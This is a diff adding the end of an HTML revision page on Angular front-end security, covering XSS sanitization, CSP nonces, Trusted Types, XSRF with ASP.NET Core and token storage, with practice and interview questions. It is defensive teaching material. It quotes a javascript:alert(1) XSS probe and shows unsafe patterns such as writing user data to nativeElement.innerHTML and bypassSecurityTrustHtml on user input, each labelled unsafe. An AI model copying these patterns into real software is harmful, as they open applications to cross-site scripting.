+<td>CSP</td>
+<td>Strict CSP with per-response nonce; no <code>&#39;unsafe-eval&#39;</code>; <code>frame-ancestors &#39;none&#39;</code></td>
+</tr>
+<tr>
+<td>Trusted Types</td>
+<td>Enabled (report-only first)</td>
+</tr>
+<tr>
+<td>XSRF</td>
+<td>Needed only for cookie auth; header/cookie names match ASP.NET Core</td>
+</tr>
+<tr>
+<td>Tokens</td>
+<td>Access token in memory; refresh token in HttpOnly cookie or BFF; none in URLs or <code>localStorage</code></td>
+</tr>
+<tr>
+<td>Templates</td>
+<td>AOT only; no runtime compilation; no server templating inside Angular templates</td>
+</tr>
+<tr>
+<td>Third-party</td>
+<td>Minimal scripts, SRI on CDN files, none on sensitive pages</td>
+</tr>
+<tr>
+<td>Dependencies</td>
+<td><code>npm audit</code>, lock file, <code>npm ci</code>, supported Angular version</td>
+</tr>
+<tr>
+<td>Access control</td>
+<td>Every rule enforced by the API; guards for UX only</td>
+</tr>
+<tr>
+<td>Secrets</td>
+<td>Nothing secret in <code>environment.ts</code> or the bundle</td>
+</tr>
+<tr>
+<td>Transport</td>
+<td>HTTPS everywhere, HSTS on the server</td>
+</tr>
+<tr>
+<td>Data</td>
+<td>No patient data in logs, analytics, error trackers or transfer state</td>
+</tr>
+</tbody></table>
+<h2>14. Practice</h2>
+<p><strong>1. A colleague wrote <code>this.el.nativeElement.innerHTML = this.claim().notes</code>. What is wrong and how do you fix it?</strong> It bypasses Angular&#39;s sanitizer and enables XSS. Use <code>&lt;div [innerHTML]=&quot;claim().notes&quot;&gt;&lt;/div&gt;</code> (sanitized), or plain <code>{{ }}</code> if formatting is not needed.</p>
+<p><strong>2. Why does <code>&lt;a [href]=&quot;userLink&quot;&gt;</code> render <code>unsafe:javascript:alert(1)</code>?</strong> Angular&#39;s URL sanitizer prefixes unsafe schemes with <code>unsafe:</code> so the link cannot run script. Do not bypass it; validate links to <code>https:</code> on input.</p>
+<p><strong>3. Configure <code>HttpClient</code> to work with an ASP.NET Core API expecting header <code>X-CSRF-TOKEN</code> and cookie <code>CSRF-TOKEN</code>.</strong></p>
+<pre><code class="language-ts">provideHttpClient(withXsrfConfiguration({ cookieName: &#39;CSRF-TOKEN&#39;, headerName: &#39;X-CSRF-TOKEN&#39; }));
+</code></pre>
+<p><strong>4. Write a CSP line that allows API calls only to the Claims API and the same origin.</strong></p>
+<pre><code class="language-text">connect-src &#39;self&#39; https://localhost:7080;
+</code></pre>
+<p><strong>5. A Viewer approved a claim using Postman. Which fix is required?</strong> Add role-based authorization to the approve endpoint on the API (<code>RequireRole(&quot;ClaimsOfficer&quot;, &quot;Admin&quot;)</code>). The Angular guard cannot prevent direct API calls.</p>
+<h2>15. Important Points, Cheat Sheet, Checklist and Interview Questions</h2>
+<p><strong>Important points</strong></p>
+<ul>
+<li>The API is the security boundary; the front end must avoid XSS and protect tokens.</li>
+<li>Angular escapes interpolation and sanitizes HTML, URL and style bindings; resource URLs are blocked unless trusted.</li>
+<li>Direct DOM writes (<code>nativeElement.innerHTML</code>) bypass Angular&#39;s protection.</li>
+<li><code>bypassSecurityTrust*</code> disables sanitization: only for constants or already-sanitized trusted content.</li>
+<li>Trusted Types and a strict CSP with per-response nonces add defence in depth.</li>
+<li><code>ngCspNonce</code> / <code>CSP_NONCE</code> let Angular add nonces to its inline styles.</li>
+<li>XSRF protection matters for cookie auth; match Angular&#39;s <code>XSRF-TOKEN</code>/<code>X-XSRF-TOKEN</code> with ASP.NET Core&#39;s antiforgery settings; relative URLs only.</li>
+<li>Keep access tokens in memory, refresh tokens in HttpOnly cookies, or use a BFF.</li>
+<li>Never compile templates from user input.</li>
+<li>Use SRI for CDN scripts, audit dependencies and stay on a supported Angular version.</li>
+<li>Guards and hidden buttons are UX; enforce authorization on the server.</li>
+</ul>
+<p><strong>Cheat sheet</strong></p>
+<pre><code class="language-ts">// Safe
+// {{ claim.patientName }}   [innerHTML]=&quot;notes&quot;   [href]=&quot;url&quot;    (sanitized)
+// Unsafe
+// el.nativeElement.innerHTML = x;   sanitizer.bypassSecurityTrustHtml(userInput);
+const clean = inject(DomSanitizer).sanitize(SecurityContext.HTML, html);
+const trusted = inject(DomSanitizer).bypassSecurityTrustResourceUrl(CONSTANT_URL);
+// CSP nonce: &lt;app-root ngCspNonce=&quot;{RANDOM}&quot;&gt;  or  { provide: CSP_NONCE, useValue: nonce }
+// Trusted Types: require-trusted-types-for &#39;script&#39;; trusted-types angular angular#bypass-security;
+provideHttpClient(withXsrfConfiguration({ cookieName: &#39;XSRF-TOKEN&#39;, headerName: &#39;X-XSRF-TOKEN&#39; }));
+// ASP.NET Core: services.AddAntiforgery(o =&gt; o.HeaderName = &quot;X-XSRF-TOKEN&quot;);
+// &lt;script src=&quot;...&quot; integrity=&quot;sha384-...&quot; crossorigin=&quot;anonymous&quot;&gt;
+// &quot;subresourceIntegrity&quot;: true   (angular.json build options)
+// npm audit --omit=dev   npm ci   ng update
+</code></pre>
+<p><strong>Checklist</strong></p>
+<ul>
+<li><input disabled="" type="checkbox"> Explain the Angular security contexts and what each does</li>
+<li><input disabled="" type="checkbox"> Find and justify every <code>bypassSecurityTrust*</code> call in the codebase</li>
+<li><input disabled="" type="checkbox"> Remove any direct <code>innerHTML</code> writes through <code>ElementRef</code> or <code>Renderer2</code></li>
+<li><input disabled="" type="checkbox"> Add a CSP header with a per-response nonce and <code>ngCspNonce</code></li>
+<li><input disabled="" type="checkbox"> Try Trusted Types in report-only mode</li>
+<li><input disabled="" type="checkbox"> Decide whether XSRF protection is needed and align names with ASP.NET Core</li>
+<li><input disabled="" type="checkbox"> Move the access token to memory and the refresh token to an HttpOnly cookie</li>
+<li><input disabled="" type="checkbox"> Verify the API enforces roles for approve/reject</li>
+<li><input disabled="" type="checkbox"> Run <code>npm audit</code> and set up automated dependency updates</li>
+</ul>
+<p><strong>Interview questions (short answers)</strong></p>
+<ol>
+<li><strong>How does Angular prevent XSS?</strong> It treats values as untrusted, escapes interpolation and sanitizes values bound to HTML, URL and style contexts.</li>
+<li><strong>Is <code>[innerHTML]</code> safe?</strong> Angular sanitizes it, removing scripts and event handlers, but it is still best avoided for plain data.</li>
+<li><strong>What does <code>bypassSecurityTrustHtml</code> do?</strong> Marks a value as trusted so Angular skips sanitization; using it with user input creates XSS.</li>
+<li><strong>When is direct DOM access dangerous?</strong> Writing data to <code>innerHTML</code> via <code>nativeElement</code> or <code>Renderer2</code> bypasses sanitization.</li>
+<li><strong>What is Trusted Types?</strong> A browser feature that requires dangerous sinks to receive policy-created values; Angular supports it with the <code>angular</code> policies.</li>
+<li><strong>How does Angular work with a strict CSP?</strong> Provide a per-request nonce via <code>ngCspNonce</code> or <code>CSP_NONCE</code> so Angular&#39;s inline styles are allowed; AOT needs no <code>unsafe-eval</code>.</li>
+<li><strong>How does <code>HttpClient</code> protect against XSRF?</strong> It copies the <code>XSRF-TOKEN</code> cookie into an <code>X-XSRF-TOKEN</code> header on same-origin mutating requests.</li>
+<li><strong>Why might XSRF not work with an ASP.NET Core API?</strong> Header/cookie names differ, or the API is on another origin and Angular skips absolute URLs.</li>
+<li><strong>Do bearer-token APIs need XSRF protection?</strong> Not for the bearer token itself, since browsers do not attach headers automatically; cookie-based auth does.</li>
+<li><strong>Where should tokens be stored?</strong> Access tokens in memory; refresh tokens in HttpOnly Secure SameSite cookies, or use a BFF.</li>
+<li><strong>What is template injection?</strong> User input being treated as an Angular template; avoid runtime compilation and mixing server templating with Angular templates.</li>
+<li><strong>What is SRI?</strong> An <code>integrity</code> hash on script/link tags so the browser rejects modified files.</li>
+<li><strong>Are route guards security?</strong> No, they improve UX; the API must enforce authorization.</li>
+<li><strong>Can you keep API secrets in <code>environment.ts</code>?</strong> No, everything in the bundle is readable by users.</li>
+<li><strong>How do you keep dependencies secure?</strong> Lock files with <code>npm ci</code>, <code>npm audit</code>, automated updates, and staying on a supported Angular version.</li>
+</ol>
+</article>
+          <p class="credit-line">Notes generated using Claude (Anthropic), for revision · <a href="../../credits/">Credits</a></p>
+          <nav class="pager"><a class="prev" href="../../angular/accessibility-and-internationalization/"><small>← Previous</small>Accessibility &amp; Internationalization</a>
+          <a class="next" href="../../angular/building-and-deploying/"><small>Next →</small>Building &amp; Deploying</a></nav></div></main>
+      <footer class="site-footer">Made with <span class="heart" aria-label="love">♥</span> by <strong>Rohit R</strong><span class="footer-sep">·</span><a href="../../credits/">Credits</a><span class="footer-sep">·</span><a href="https://github.com/rohit-rambade/exec-recall" target="_blank" rel="noopener">Contribute on GitHub</a></footer>
+    </div>
+    <aside class="toc" id="toc"></aside>
+  </div>
+  <div class="scrim" id="scrim"></div>
+
+  <div class="search-modal" id="searchModal" hidden>
+    <div class="search-box">
+      <div class="search-input-row">
+        <svg viewBox="0 0 24 24" width="18" height="18"><circle cx="11" cy="11" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path d="m20 20-3.5-3.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+        <input id="searchInput" type="search" placeholder="Search topics, headings and content…" autocomplete="off">
+        <kbd>Esc</kbd>
+      </div>
+      <div class="search-results" id="searchResults"></div>
+    </div>
+  </div>
+
+  <button class="to-top" id="toTop" aria-label="Back to top">↑</button>
+
+  <script src="../../assets/vendor/marked.min.js"></script>
+  <script src="../../assets/vendor/highlight.min.js"></script>
+  <script src="../../site-data.js"></script>
+  <script src="../../assets/app.js"></script>
+</body>
+</html>
